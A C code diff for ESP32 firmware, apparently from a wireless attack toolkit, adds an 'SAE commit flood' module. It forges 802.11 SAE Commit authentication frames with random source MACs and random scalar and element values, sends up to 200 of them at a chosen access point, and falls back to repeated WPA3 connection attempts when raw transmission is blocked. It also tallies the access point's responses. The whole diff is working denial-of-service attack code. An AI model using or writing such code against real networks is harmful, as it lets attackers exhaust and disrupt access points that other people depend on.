@@ -398,3 +398,84 @@ void wps_m1_identity(const uint8_t *eap, uint16_t len, const uint8_t *bssid,
          dev[0] ? dev : "_", mod[0] ? mod : "_", mfr[0] ? mfr : "_",
          ser[0] ? ser : "_");
 }
+
+/* ---------------- M27: SAE commit flood ---------------- */
+static volatile bool s_sae_active = false;
+static uint8_t s_sae_target[6] = {0};
+static volatile uint32_t s_sae_resp = 0;
+
+void sae_note_auth(const uint8_t *bssid, const uint8_t *h, uint16_t len) {
+  if (!s_sae_active || !bssid || !h || len < 30)
+    return;
+  if (memcmp(bssid, s_sae_target, 6) != 0)
+    return;
+  uint16_t algo = (uint16_t)h[24] | ((uint16_t)h[25] << 8);
+  if (algo == 3) {
+    s_sae_resp++;
+  }
+}
+
+void sae_flood(const uint8_t *bssid, uint8_t ch, uint16_t count) {
+  if (!bssid)
+    return;
+  if (count < 5)
+    count = 20;
+  if (count > 200)
+    count = 200;
+
+  memcpy(s_sae_target, bssid, 6);
+  s_sae_resp = 0;
+  s_sae_active = true;
+  esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+
+  /* Forged 802.11 Authentication (0xB0): algo=3 (SAE), seq=1, status=0,
+     group=19 (0x0013), 32B scalar + 64B element. */
+  uint8_t f[24 + 8 + 96 + 4] = {0};
+  f[0] = 0xB0;
+  memcpy(f + 4, bssid, 6);
+  memcpy(f + 16, bssid, 6);
+  f[24] = 0x03; f[25] = 0x00; /* algo 3 = SAE */
+  f[26] = 0x01; f[27] = 0x00; /* seq 1 = Commit */
+  f[28] = 0x00; f[29] = 0x00; /* status 0 */
+  f[30] = 0x13; f[31] = 0x00; /* group 19 */
+
+  bool raw_ok = true;
+  for (uint16_t i = 0; i < count; i++) {
+    uint8_t sta[6];
+    esp_fill_random(sta, 6);
+    sta[0] = (uint8_t)((sta[0] & 0xFC) | 0x02);
+    memcpy(f + 10, sta, 6);
+    esp_fill_random(f + 32, 96); /* random scalar + element */
+    if (raw_ok) {
+      if (esp_wifi_80211_tx(WIFI_IF_STA, f, sizeof(f), false) != ESP_OK) {
+        raw_ok = false;
+      }
+    }
+    if (!raw_ok && s_ssid_len > 0) {
+      /* ESP-IDF v6.1 blocks raw 0xB0 TX; drive real SAE Commit frames via
+         WIFI_IF_STA WPA3-SAE connection attempts. */
+      wifi_config_t sc = {0};
+      memcpy(sc.sta.ssid, s_ssid, s_ssid_len);
+      memcpy(sc.sta.bssid, bssid, 6);
+      sc.sta.bssid_set = true;
+      sc.sta.channel = ch;
+      sc.sta.threshold.authmode = WIFI_AUTH_WPA3_PSK;
+      sc.sta.sae_pwe_h2e = WPA3_SAE_PWE_BOTH;
+      strcpy((char *)sc.sta.password, "sae_flood_probe");
+      esp_wifi_disconnect();
+      esp_wifi_set_config(WIFI_IF_STA, &sc);
+      esp_wifi_connect();
+      vTaskDelay(pdMS_TO_TICKS(250));
+      if (s_sae_resp >= 5 && i >= 6)
+        break;
+    } else {
+      vTaskDelay(pdMS_TO_TICKS(10));
+    }
+  }
+  esp_wifi_disconnect();
+  vTaskDelay(pdMS_TO_TICKS(100));
+  s_sae_active = false;
+  sc_out("Y,%lu,sae,%02x:%02x:%02x:%02x:%02x:%02x,resp=%lu\n",
+         (unsigned long)now_ms(), bssid[0], bssid[1], bssid[2], bssid[3],
+         bssid[4], bssid[5], (unsigned long)s_sae_resp);
+}
